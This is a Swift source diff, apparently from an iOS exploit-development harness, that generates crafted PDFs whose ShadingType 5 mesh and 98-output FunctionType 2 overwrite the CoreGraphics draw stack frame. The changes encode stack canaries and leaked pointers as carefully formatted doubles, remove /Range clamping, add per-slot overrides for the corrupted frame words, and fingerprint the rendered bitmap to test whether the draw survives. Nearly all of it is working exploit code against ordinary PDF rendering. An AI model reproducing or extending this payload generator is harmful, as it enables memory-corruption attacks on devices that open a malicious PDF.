@@ -84,32 +84,60 @@ enum ShadingGen {
 
     /// Exact fixed-point decimal (no exponent notation — PDF real syntax).
     static func fmtNum(_ v: Double) -> String {
+        if v == 0 { return "0" }
         if v == v.rounded() && abs(v) < 1e15 {
             return String(Int64(v))
         }
-        return String(format: "%.17f", v)
+        // Fixed-point PDF real syntax (no exponent). For tiny magnitudes the
+        // fractional precision must cover the leading zeros so the value
+        // round-trips to the same 64-bit pattern (e.g. a stack canary or a
+        // pointer read as a subnormal double needs ~330 fractional digits).
+        let a = abs(v)
+        var prec = 17
+        if a < 1.0 {
+            let order = Int(floor(log10(a)))
+            prec = max(17, 20 - order)
+        }
+        return String(format: "%.*f", prec, v)
     }
 
-    /// slotBits: out-slot → target bit pattern (N-power construction).
-    static func pdfData(r: Int, slotBits: [Int: UInt64], pad: Int) -> Data {
+    /// slotBits: out-slot → target bit pattern (N-power construction by
+    /// default: C0=0, C1=B/P). Slots in directC0Slots use the direct form
+    /// C0=B, C1=0 instead, which carries huge-exponent finite doubles that
+    /// B/P overflows; omitRange drops /Range so those values are not clamped.
+    static func pdfData(r: Int, slotBits: [Int: UInt64], pad: Int,
+                        directC0Slots: Set<Int> = [],
+                        omitRange: Bool = false) -> Data {
         var c0 = [String](repeating: "1", count: r)
         var c1 = [String](repeating: "1", count: r)
         for (k, bits) in slotBits {
             precondition(k < r, "slot \(k) beyond R=\(r)")
-            c0[k] = "0"
-            c1[k] = fmtNum(Double(bitPattern: bits) / P)
+            let d = Double(bitPattern: bits)
+            if directC0Slots.contains(k) {
+                precondition(d.isFinite, "direct C0 requires finite bits \(String(bits, radix: 16))")
+                c0[k] = fmtNum(d)
+                c1[k] = "0"
+            } else {
+                c0[k] = "0"
+                c1[k] = fmtNum(d / P)
+            }
         }
         let stream = packStream(rows: 2, param: 1)
-        let wide = String(format: "%.0f", 1e30)
+        // A finite range wide enough not to clamp any finite double: the
+        // direct-C0 path needs to carry canary/register bit patterns whose
+        // double interpretation can exceed 1e30.
+        let wide = String(format: "%.0f", 1e308)
         let rng = (0..<r).map { _ in "-" + wide + " " + wide }
             .joined(separator: " ")
         let shadingDict = "<< /ShadingType 5 /ColorSpace /DeviceGray "
             + "/BitsPerCoordinate \(bpcCoord) /BitsPerComponent \(bpcComp) "
             + "/VerticesPerRow 2 /Decode [0 200 0 200 0 1] "
             + "/Function 6 0 R /Length \(stream.count) >>"
-        let funcDict = "<< /FunctionType 2 /Domain [0 1] /N 134 "
+        var funcDict = "<< /FunctionType 2 /Domain [0 1] /N 134 "
             + "/C0 [\(c0.joined(separator: " "))] "
-            + "/C1 [\(c1.joined(separator: " "))] /Range [\(rng)] >>"
+            + "/C1 [\(c1.joined(separator: " "))]"
+        if !omitRange { funcDict += " /Range [\(rng)]" }
+        funcDict += " >>"
         var content = Data(" /Sh1 sh".utf8)
         content.append(Data(repeating: 0x20, count: pad))
 
@@ -519,7 +547,12 @@ enum ShadingSelftest {
                             paramsBase: UInt64? = nil,
                             paramsBaseRel: Int64? = nil,
                             probeWrite: Bool = false,
-                            probeOff: UInt64 = 0x2c) -> String {
+                            probeOff: UInt64 = 0x2c,
+                            slotOverrides: [Int: UInt64] = [:],
+                            slotPtrOverrides: [Int: Int] = [:],
+                            functionOutputs: Int = 98,
+                            directC0Slots: Set<Int> = [],
+                            omitRange: Bool = false) -> String {
         var lines: [String] = []
         let leak = stackLeak()
         // fp_draw = leak - fpOff, measured in-process: the C trap's ucontext
@@ -706,7 +739,19 @@ enum ShadingSelftest {
             // detector: C1[0] = 0xdead0000 -> plant 7x that in the raw array
             slotBits[60] = 7 &* UInt64(0x0000_0000_dead_0000)
         }
-        let data = ShadingGen.pdfData(r: 98, slotBits: slotBits, pad: 100)
+        // Generic late slot overrides for the post-loop RenderTriangleMesh
+        // experiments: applied after every built-in plant so callers can set
+        // the 98 CGFunction output words (which alias the draw frame) freely.
+        for (k, v) in slotOverrides where k >= 0 && k < functionOutputs { slotBits[k] = v }
+        for (k, src) in slotPtrOverrides where k >= 0 && k < functionOutputs && src >= -1024 && src < 256 {
+            slotBits[k] = slot(src)
+        }
+        var effectiveSlotBits = [Int: UInt64]()
+        for (k, v) in slotBits where k >= 0 && k < functionOutputs {
+            effectiveSlotBits[k] = v
+        }
+        let data = ShadingGen.pdfData(r: functionOutputs, slotBits: effectiveSlotBits, pad: 100,
+                                      directC0Slots: directC0Slots, omitRange: omitRange)
         let docDir = NSSearchPathForDirectoriesInDomains(
             .documentDirectory, .userDomainMask, true)[0]
         let pdfPath = docDir + "/shading_selftest.pdf"
@@ -888,6 +933,64 @@ enum ShadingSelftest {
             lines.append(s)
         }
         lines.append("draw returned — SURVIVED")
+        // Inspect the returned bitmap: for a surviving fm23 draw this shows
+        // whether _RenderTriangleMesh returned true and the caller's
+        // CGContextDrawImage produced non-blank pixels in the output context.
+        if let img = ctx.makeImage() {
+            if let cf = img.dataProvider?.data {
+                let d = cf as Data
+                let w = img.width
+                let h = img.height
+                let bpr = img.bytesPerRow
+                var nonzero = 0
+                var minv = 255
+                var maxv = 0
+                var sx = w
+                var sy = h
+                var ex = -1
+                var ey = -1
+                var sum: UInt64 = 0
+                var hash: UInt64 = 0xcbf29ce484222325
+                d.withUnsafeBytes { (raw: UnsafeRawBufferPointer) in
+                    let bytes = raw.bindMemory(to: UInt8.self)
+                    for y in 0..<h {
+                        for x in 0..<w {
+                            let p = y * bpr + x
+                            if p < bytes.count {
+                                let v = bytes[p]
+                                if v != 0 {
+                                    nonzero += 1
+                                    if x < sx { sx = x }
+                                    if y < sy { sy = y }
+                                    if x > ex { ex = x }
+                                    if y > ey { ey = y }
+                                }
+                                if Int(v) < minv { minv = Int(v) }
+                                if Int(v) > maxv { maxv = Int(v) }
+                                sum += UInt64(v)
+                            }
+                        }
+                    }
+                    for b in bytes {
+                        hash = (hash ^ UInt64(b)) &* 0x100000001b3
+                    }
+                }
+                if nonzero == 0 { minv = 0 }
+                lines.append(String(format:
+                    "bitmap: %dx%d bpr=%d bpp=%d bytes=%d nonzero=%d bbox=(%d,%d)-(%d,%d) min=%d max=%d sum=%llu fnv=%016llx",
+                    w, h, bpr, img.bitsPerPixel, d.count, nonzero,
+                    sx, sy, ex, ey, minv, maxv, sum, hash))
+            } else {
+                lines.append("bitmap: makeImage ok but dataProvider.data nil")
+            }
+            if let png = UIImage(cgImage: img).pngData() {
+                let pngPath = docDir + "/shading_bitmap.png"
+                try? png.write(to: URL(fileURLWithPath: pngPath))
+                lines.append("bitmap png: \(pngPath) (\(png.count) bytes)")
+            }
+        } else {
+            lines.append("bitmap: makeImage returned nil")
+        }
         return lines.joined(separator: "\n") + "\n"
     }
 
